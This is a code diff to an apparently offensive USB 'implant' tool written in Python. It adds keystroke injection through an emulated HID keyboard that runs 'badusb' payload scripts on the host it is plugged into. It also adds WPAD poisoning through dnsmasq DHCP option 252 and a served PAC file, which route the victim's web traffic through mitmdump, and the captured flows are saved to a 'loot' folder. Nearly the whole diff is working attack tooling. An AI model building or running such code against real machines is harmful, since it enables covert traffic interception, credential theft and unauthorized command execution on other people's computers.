@@ -21,6 +21,7 @@ from pathlib import Path
 
 from ..config import Paths
 from .capability import tool
+from . import badusb
 
 GADGET_DIR = Path("/sys/kernel/config/usb_gadget/cinder_plug")
 UDC_DIR = Path("/sys/class/udc")
@@ -148,7 +149,16 @@ def _wait_interface(timeout: float = 8.0) -> str:
     return ""
 
 
-def _setup_gadget(mode: str) -> str:
+def _wait_hid(timeout: float = 5.0) -> bool:
+    end = time.monotonic() + timeout
+    while time.monotonic() < end:
+        if Path("/dev/hidg0").exists():
+            return True
+        time.sleep(0.1)
+    return False
+
+
+def _setup_gadget(mode: str, hid: bool = False) -> str:
     func_name = "ecm" if mode == "ecm" else "rndis"
     module = f"usb_f_{func_name}"
     rc, text = _run(["modprobe", "libcomposite"])
@@ -157,12 +167,17 @@ def _setup_gadget(mode: str) -> str:
     rc, text = _run(["modprobe", module])
     if rc != 0:
         raise RuntimeError(f"{module}: {text}")
+    if hid:
+        rc, text = _run(["modprobe", "usb_f_hid"])
+        if rc != 0:
+            raise RuntimeError(f"usb_f_hid: {text}")
     _teardown_gadget()
     GADGET_DIR.mkdir(parents=True, exist_ok=True)
     for directory in (
         GADGET_DIR / "strings" / "0x409",
         GADGET_DIR / "configs" / "c.1" / "strings" / "0x409",
         GADGET_DIR / "functions" / f"{func_name}.usb0",
+        *([GADGET_DIR / "functions" / "hid.usb0"] if hid else []),
     ):
         directory.mkdir(parents=True, exist_ok=True)
     _write(GADGET_DIR / "idVendor", "0x1d6b")
@@ -179,6 +194,15 @@ def _setup_gadget(mode: str) -> str:
     link = GADGET_DIR / "configs" / "c.1" / f"{func_name}.usb0"
     if not link.exists():
         os.symlink(func, link)
+    if hid:
+        hid_func = GADGET_DIR / "functions" / "hid.usb0"
+        _write(hid_func / "protocol", "1")
+        _write(hid_func / "subclass", "1")
+        _write(hid_func / "report_length", "8")
+        (hid_func / "report_desc").write_bytes(badusb.REPORT_DESC)
+        hid_link = GADGET_DIR / "configs" / "c.1" / "hid.usb0"
+        if not hid_link.exists():
+            os.symlink(hid_func, hid_link)
     udc = _udc()
     if not udc:
         _teardown_gadget()
@@ -212,7 +236,8 @@ def _default_route_iface() -> str:
     return ""
 
 
-def _dnsmasq_conf(paths: Paths, iface: str, portal: bool) -> Path:
+def _dnsmasq_conf(paths: Paths, iface: str, portal: bool,
+                  proxy: bool = False) -> Path:
     root = paths.data / "plug"
     root.mkdir(parents=True, exist_ok=True)
     conf = root / "dnsmasq.conf"
@@ -232,9 +257,17 @@ def _dnsmasq_conf(paths: Paths, iface: str, portal: bool) -> Path:
     ]
     if portal:
         lines.append(f"address=/#/{ADDR}")
+    if proxy:
+        lines.append(f"address=/wpad/{ADDR}")
+        lines.append(f'dhcp-option=252,"http://{ADDR}/wpad.dat"')
     conf.write_text("\n".join(lines) + "\n", encoding="utf-8")
     return conf
 
+
+_WPAD_PAC = f"""function FindProxyForURL(url, host) {{
+  return "PROXY {ADDR}:8080; DIRECT";
+}}
+"""
 
 _PORTAL_PAGE = """<!doctype html>
 <html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
@@ -266,6 +299,10 @@ class _PortalHandler(BaseHTTPRequestHandler):
         self.wfile.write(body)
 
     def do_GET(self):  # noqa: N802
+        if self.path.split("?", 1)[0] in ("/wpad.dat", "/wpad.da", "/proxy.pac"):
+            self._send(200, _WPAD_PAC.encode(),
+                       "application/x-ns-proxy-autoconfig")
+            return
         self._send(200, _PORTAL_PAGE.encode())
 
     def do_POST(self):  # noqa: N802
@@ -294,6 +331,26 @@ def _start_portal(paths: Paths) -> ThreadingHTTPServer:
                               name="cinder-plug-portal")
     thread.start()
     return server
+
+
+def _start_proxy(paths: Paths) -> subprocess.Popen | None:
+    if tool("mitmdump") is None:
+        return None
+    root = paths.data / "loot" / "plug"
+    root.mkdir(parents=True, exist_ok=True)
+    stamp = dt.datetime.now().strftime("%Y%m%d-%H%M%S")
+    flows = root / f"proxy-{stamp}.mitm"
+    try:
+        proc = subprocess.Popen(
+            ["mitmdump", "-q", "-p", "8080",
+             "--set", f"save_stream_file={flows}"],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+        )
+    except OSError:
+        return None
+    SESSION["proxy_pid"] = proc
+    SESSION["proxy_flows"] = flows
+    return proc
 
 
 def _start_capture(paths: Paths, iface: str) -> subprocess.Popen | None:
@@ -365,7 +422,8 @@ def _disable_nat() -> None:
 
 
 def start(paths: Paths, mode: str = "ecm", portal: bool = False,
-          nat: bool = False, job=None) -> str:
+          nat: bool = False, proxy: bool = False, hid: bool = False,
+          script: Path | None = None, job=None) -> str:
     """Start the USB Ethernet implant.  Caller must confirm first."""
     mode = mode if mode in MODES else "ecm"
     with STATE_LOCK:
@@ -378,9 +436,13 @@ def start(paths: Paths, mode: str = "ecm", portal: bool = False,
         SESSION["paths"] = paths
         SESSION["mode"] = mode
         if job:
-            job.log(f"# Cinder Plug mode={mode} portal={portal} nat={nat}")
-        iface = _setup_gadget(mode)
+            job.log(f"# Cinder Plug mode={mode} portal={portal} nat={nat} "
+                    f"proxy={proxy} hid={hid}")
+        if hid and job:
+            job.log("# composite USB Ethernet + HID keyboard")
+        iface = _setup_gadget(mode, hid=hid)
         SESSION["iface"] = iface
+        SESSION["hid"] = hid
         if job:
             job.log(f"+ USB Ethernet {iface}")
         rc, text = _run(["ip", "addr", "replace", f"{ADDR}/{PREFIX}", "dev", iface])
@@ -388,7 +450,7 @@ def start(paths: Paths, mode: str = "ecm", portal: bool = False,
             _stop_locked()
             raise RuntimeError(f"ip addr: {text}")
         _run(["ip", "link", "set", iface, "up"])
-        conf = _dnsmasq_conf(paths, iface, portal)
+        conf = _dnsmasq_conf(paths, iface, portal, proxy=proxy)
         try:
             dnsmasq = subprocess.Popen(
                 ["dnsmasq", "--keep-in-foreground", f"--conf-file={conf}"],
@@ -400,7 +462,7 @@ def start(paths: Paths, mode: str = "ecm", portal: bool = False,
         SESSION["dnsmasq"] = dnsmasq
         if job:
             job.log(f"+ DHCP/DNS on {ADDR}/{PREFIX}")
-        if portal:
+        if portal or proxy:
             try:
                 SESSION["portal"] = _start_portal(paths)
             except OSError as exc:
@@ -409,7 +471,15 @@ def start(paths: Paths, mode: str = "ecm", portal: bool = False,
                     job.log(f"!portal: {exc}")
             else:
                 if job:
-                    job.log(f"+ portal http://{ADDR}/")
+                    job.log(f"+ web http://{ADDR}/")
+        if proxy:
+            proc = _start_proxy(paths)
+            if proc is None:
+                SESSION["proxy_error"] = "mitmdump is missing"
+                if job:
+                    job.log("!mitmdump is missing; WPAD proxy not started")
+            elif job:
+                job.log(f"+ WPAD proxy port 8080 -> {SESSION.get('proxy_flows')}")
         capture = _start_capture(paths, iface)
         if capture is not None:
             SESSION["tcpdump"] = capture
@@ -420,6 +490,20 @@ def start(paths: Paths, mode: str = "ecm", portal: bool = False,
             SESSION["nat_detail"] = detail
             if job:
                 job.log(("+ " if "NAT via" in detail else "!") + detail)
+        if hid and script is not None:
+            if job:
+                job.log(f"# HID payload {script.name}")
+            try:
+                if not _wait_hid():
+                    raise RuntimeError("HID device did not appear")
+                code = badusb.run_script(script, paths, job)
+                SESSION["hid_code"] = code
+                if job:
+                    job.log(("+ " if code == 0 else "!") + f"HID payload result {code}")
+            except Exception as exc:
+                SESSION["hid_error"] = str(exc)
+                if job:
+                    job.log(f"!HID payload: {exc}")
     return iface
 
 
@@ -473,7 +557,13 @@ def status(paths: Paths) -> dict[str, object]:
         "iface": iface,
         "ip": ip,
         "mode": str(SESSION.get("mode") or ""),
+        "hid": bool(SESSION.get("hid")),
+        "hid_code": SESSION.get("hid_code"),
+        "hid_error": str(SESSION.get("hid_error") or ""),
         "portal": "portal" in SESSION,
+        "proxy": SESSION.get("proxy_pid") is not None,
+        "proxy_flows": SESSION.get("proxy_flows"),
+        "proxy_error": str(SESSION.get("proxy_error") or ""),
         "portal_error": str(SESSION.get("portal_error") or ""),
         "nat": str(SESSION.get("nat_detail") or ""),
         "leases": leases,
